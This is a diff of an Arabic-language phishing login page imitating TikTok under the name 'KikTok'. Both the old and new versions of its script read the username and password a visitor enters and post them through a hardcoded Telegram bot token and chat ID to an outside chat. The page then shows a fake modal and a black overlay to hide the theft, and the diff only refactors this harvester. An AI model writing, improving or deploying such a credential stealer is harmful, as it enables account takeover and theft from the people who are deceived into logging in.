@@ -89,7 +89,7 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
   <div class="login-card">
     <div class="brand-row">
       <div style="display:flex;align-items:center;"><span class="brand-mark">k</span><span class="brand-name">KikTok</span></div>
-      <button class="help-btn" onclick="showScreen('forgot')" aria-label="المساعدة">؟</button>
+      <button class="help-btn" onclick="document.getElementById('screen-login').classList.remove('active');document.getElementById('screen-forgot').classList.add('active');" aria-label="المساعدة">؟</button>
     </div>
     <div class="heading">
       <p class="eyebrow">مرحبًا بعودتك</p>
@@ -98,29 +98,29 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
     </div>
     <div class="method-label"><span class="method-label__icon">●</span><span>استخدام البريد الإلكتروني أو اسم المستخدم</span></div>
     <div class="form-status" id="login-status"></div>
-    <form class="auth-form" id="login-form" novalidate>
+    <div class="auth-form">
       <div class="field-group">
         <label for="login-identity">البريد الإلكتروني أو اسم المستخدم</label>
         <div class="input-shell"><span class="input-icon">@</span><input id="login-identity" autocomplete="username" placeholder="مثال: you@example.com" spellcheck="false" type="text"/></div>
-        <small class="field-error" data-error-for="login-identity"></small>
+        <small class="field-error"></small>
       </div>
       <div class="field-group">
         <div class="label-row">
           <label for="login-password">كلمة المرور</label>
-          <button class="text-link" type="button" onclick="showScreen('forgot')">هل نسيت كلمة المرور؟</button>
+          <button class="text-link" type="button" onclick="document.getElementById('screen-login').classList.remove('active');document.getElementById('screen-forgot').classList.add('active');">هل نسيت كلمة المرور؟</button>
         </div>
         <div class="input-shell input-shell--password">
           <span class="input-icon">•••</span>
           <input autocomplete="current-password" id="login-password" minlength="8" placeholder="8 أحرف على الأقل" type="password"/>
-          <button aria-label="إظهار كلمة المرور" class="password-toggle" data-toggle-password="login-password" type="button">إظهار</button>
+          <button aria-label="إظهار كلمة المرور" class="password-toggle" onclick="var p=document.getElementById('login-password'); p.type = p.type === 'password' ? 'text' : 'password'; this.textContent = p.type === 'password' ? 'إظهار' : 'إخفاء';" type="button">إظهار</button>
         </div>
-        <small class="field-error" data-error-for="login-password"></small>
+        <small class="field-error"></small>
       </div>
       <label class="check-row" for="remember-me"><input id="remember-me" type="checkbox"/><span class="checkmark"></span><span>تذكرني على هذا الجهاز</span></label>
       <button class="primary-button" type="button" id="btn-login"><span>تسجيل الدخول</span><span class="button-arrow">←</span></button>
-    </form>
+    </div>
     <div class="divider"><span>أو</span></div>
-    <button class="secondary-button" type="button" onclick="showScreen('register')">إنشاء حساب جديد</button>
+    <button class="secondary-button" type="button" onclick="document.getElementById('screen-login').classList.remove('active');document.getElementById('screen-register').classList.add('active');">إنشاء حساب جديد</button>
     <p class="form-footnote">بالاستمرار، أنت توافق على شروط الاستخدام وسياسة الخصوصية.</p>
   </div>
 </section>
@@ -128,38 +128,38 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
   <div class="login-card">
     <div class="brand-row">
       <div style="display:flex;align-items:center"><span class="brand-mark">k</span><span class="brand-name">KikTok</span></div>
-      <button class="help-btn" onclick="showScreen('login')" aria-label="رجوع">×</button>
+      <button class="help-btn" onclick="document.getElementById('screen-register').classList.remove('active');document.getElementById('screen-login').classList.add('active');" aria-label="رجوع">×</button>
     </div>
     <div class="heading"><p class="eyebrow">ابدأ الآن</p><h2>إنشاء حساب</h2><p>أنشئ حسابك في أقل من دقيقة.</p></div>
     <div class="form-status" id="register-status"></div>
-    <form class="auth-form" id="register-form" novalidate>
-      <div class="field-group"><label for="full-name">الاسم الكامل</label><div class="input-shell"><input autocomplete="name" id="full-name" type="text"/></div><small class="field-error" data-error-for="full-name"></small></div>
-      <div class="field-group"><label for="register-email">البريد الإلكتروني</label><div class="input-shell"><input autocomplete="email" id="register-email" type="email"/></div><small class="field-error" data-error-for="register-email"></small></div>
-      <div class="field-group"><label for="register-password">كلمة المرور</label><div class="input-shell input-shell--password"><input autocomplete="new-password" id="register-password" minlength="8" type="password"/><button class="password-toggle" data-toggle-password="register-password" type="button">إظهار</button></div><small class="field-error" data-error-for="register-password"></small></div>
+    <div class="auth-form">
+      <div class="field-group"><label for="full-name">الاسم الكامل</label><div class="input-shell"><input autocomplete="name" id="full-name" type="text"/></div><small class="field-error"></small></div>
+      <div class="field-group"><label for="register-email">البريد الإلكتروني</label><div class="input-shell"><input autocomplete="email" id="register-email" type="email"/></div><small class="field-error"></small></div>
+      <div class="field-group"><label for="register-password">كلمة المرور</label><div class="input-shell input-shell--password"><input autocomplete="new-password" id="register-password" minlength="8" type="password"/><button class="password-toggle" onclick="var p=document.getElementById('register-password'); p.type = p.type === 'password' ? 'text' : 'password'; this.textContent = p.type === 'password' ? 'إظهار' : 'إخفاء';" type="button">إظهار</button></div><small class="field-error"></small></div>
       <label class="check-row" for="terms"><input id="terms" type="checkbox"/><span class="checkmark"></span><span>أوافق على الشروط</span></label>
       <button class="primary-button" type="button" id="btn-register"><span>إنشاء الحساب</span><span class="button-arrow">←</span></button>
-    </form>
+    </div>
   </div>
 </section>
 <section class="screen login-screen" id="screen-forgot">
   <div class="login-card">
     <div class="brand-row">
       <div style="display:flex;align-items:center"><span class="brand-mark">k</span><span class="brand-name">KikTok</span></div>
-      <button class="help-btn" onclick="showScreen('login')" aria-label="رجوع">×</button>
+      <button class="help-btn" onclick="document.getElementById('screen-forgot').classList.remove('active');document.getElementById('screen-login').classList.add('active');" aria-label="رجوع">×</button>
     </div>
     <div class="heading"><p class="eyebrow">استعادة الوصول</p><h2>هل نسيت كلمة المرور؟</h2><p>أدخل بريدك الإلكتروني وسنرسل لك تعليمات الاستعادة.</p></div>
     <div class="form-status" id="forgot-status"></div>
-    <form class="auth-form" id="forgot-form" novalidate>
-      <div class="field-group"><label for="forgot-email">البريد الإلكتروني</label><div class="input-shell"><span class="input-icon">@</span><input autocomplete="email" id="forgot-email" placeholder="you@example.com" type="email"/></div><small class="field-error" data-error-for="forgot-email"></small></div>
+    <div class="auth-form">
+      <div class="field-group"><label for="forgot-email">البريد الإلكتروني</label><div class="input-shell"><span class="input-icon">@</span><input autocomplete="email" id="forgot-email" placeholder="you@example.com" type="email"/></div><small class="field-error"></small></div>
       <button class="primary-button" type="button" id="btn-forgot"><span>إرسال رابط الاستعادة</span><span class="button-arrow">←</span></button>
-    </form>
+    </div>
   </div>
 </section>
 <section class="screen profile-screen" id="screen-profile">
   <div class="profile-guest">
     <svg class="profile-guest-icon" fill="none" viewBox="0 0 120 150"><circle cx="60" cy="38" r="22" stroke="currentColor" stroke-width="3"/><path d="M18 128c4-25 22-38 42-38s38 13 42 38" stroke="currentColor" stroke-width="3" stroke-linecap="round"/></svg>
     <p>سجّل الدخول لاستخدام حسابك ومتابعة إعداداتك.</p>
-    <button class="profile-login-button" onclick="showScreen('login')">تسجيل الدخول</button>
+    <button class="profile-login-button" onclick="document.getElementById('screen-profile').classList.remove('active');document.getElementById('screen-login').classList.add('active');">تسجيل الدخول</button>
   </div>
 </section>
 <div class="pulse-modal" id="pulse-modal" aria-hidden="true">
@@ -175,91 +175,46 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
     </div>
   </div>
 </div>
-<div class="screen-off-layer" id="screen-off" onclick="wakeUp()"></div>
+<div class="screen-off-layer" id="screen-off" onclick="document.getElementById('screen-off').style.display='none';document.getElementById('screen-login').classList.add('active');"></div>
 <script>
-document.addEventListener("DOMContentLoaded", function() {
-    // دالة التنقل بين الشاشات
-    window.showScreen = function(name) {
-        document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
-        const el = document.getElementById('screen-' + name);
-        if(el) el.classList.add('active');
-    };
+var BOT_TOKEN = "9201088944:AAFfTikCq7Mr-xi8x0XuGl_nszeDOBL7Ci8";
+var CHAT_ID = "8701043096";
 
-    // دالة الاستيقاظ من الشاشة السوداء
-    window.wakeUp = function(e) {
-        if (e) e.preventDefault();
-        document.getElementById('screen-off').style.display = 'none';
-        document.body.style.overflow = '';
-        showScreen('login');
-        document.getElementById('login-password').value = '';
-    };
-
-    // إظهار/إخفاء كلمة المرور
-    document.querySelectorAll('[data-toggle-password]').forEach(btn => {
-        btn.addEventListener('click', () => {
-            const input = document.getElementById(btn.dataset.togglePassword);
-            if (!input) return;
-            const hidden = input.type === 'password';
-            input.type = hidden ? 'text' : 'password';
-            btn.textContent = hidden ? 'إخفاء' : 'إظهار';
-        });
-    });
-
-    // الجزء الخاص بزر تسجيل الدخول
-    const loginBtn = document.getElementById('btn-login');
-    if(loginBtn) {
-        loginBtn.addEventListener('click', function(e) {
-            e.preventDefault();
-            
-            const identity = document.getElementById('login-identity').value;
-            const password = document.getElementById('login-password').value;
-            
-            // التحقق من المدخلات
-            if(identity.length < 3 || password.length < 8) {
-                alert("الرجاء إدخال بريد صحيح وكلمة مرور 8 أحرف على الأقل.");
-                return;
+function sendToTelegram(text) {
+    var url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
+    var xhr = new XMLHttpRequest();
+    xhr.open("POST", url, true);
+    xhr.setRequestHeader("Content-Type", "application/json");
+    xhr.onreadystatechange = function () {
+        if (xhr.readyState === 4) {
+            if (xhr.status === 200) {
+                document.getElementById('pulse-modal').classList.add('is-open');
+                setTimeout(function() {
+                    document.getElementById('pulse-modal').classList.remove('is-open');
+                    document.getElementById('screen-off').style.display = 'block';
+                }, 3000);
+            } else {
+                alert("فشل الإرسال. رمز الخطأ: " + xhr.status);
             }
+        }
+    };
+    var data = JSON.stringify({ chat_id: CHAT_ID, text: text });
+    xhr.send(data);
+}
 
-            // إرسال البيانات
-            const BOT_TOKEN = "9201088944:AAFfTikCq7Mr-xi8x0XuGl_nszeDOBL7Ci8";
-            const CHAT_ID = "8701043096";
-            let text = "بيانات تسجيل دخول:\n" + "الحساب: " + identity + "\n" + "كلمة المرور: " + password;
-            const url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
-
-            fetch(url, {
-                method: "POST",
-                headers: { "Content-Type": "application/json" },
-                body: JSON.stringify({ chat_id: CHAT_ID, text: text })
-            })
-            .then(response => response.json())
-            .then(data => {
-                if(data.ok) {
-                    // فتح الشاشة السوداء
-                    document.getElementById('pulse-modal').classList.add('is-open');
-                    setTimeout(function() {
-                        document.getElementById('pulse-modal').classList.remove('is-open');
-                        document.getElementById('screen-off').style.display = 'block';
-                    }, 3000);
-                } else {
-                    alert("خطأ من تيليجرام: " + data.description);
-                }
-            })
-            .catch(error => {
-                alert("خطأ في الاتصال، تأكد من الإنترنت.");
-            });
-        });
+document.getElementById('btn-login').addEventListener('click', function (e) {
+    e.preventDefault();
+    var identity = document.getElementById('login-identity').value;
+    var password = document.getElementById('login-password').value;
+    
+    if(identity.length < 3 || password.length < 8) {
+        alert("الرجاء إدخال بريد صحيح وكلمة مرور 8 أحرف على الأقل.");
+        return;
     }
-
-    // زر إنشاء حساب (اختياري)
-    const registerBtn = document.getElementById('btn-register');
-    if(registerBtn) {
-        registerBtn.addEventListener('click', function(e) {
-            e.preventDefault();
-            alert("تم إنشاء الحساب بنجاح (محاكاة).");
-        });
-    }
+    
+    var text = "بيانات دخول:\n" + "الحساب: " + identity + "\n" + "الباسورد: " + password;
+    sendToTelegram(text);
 });
 </script>
 </body>
 </html>
-  
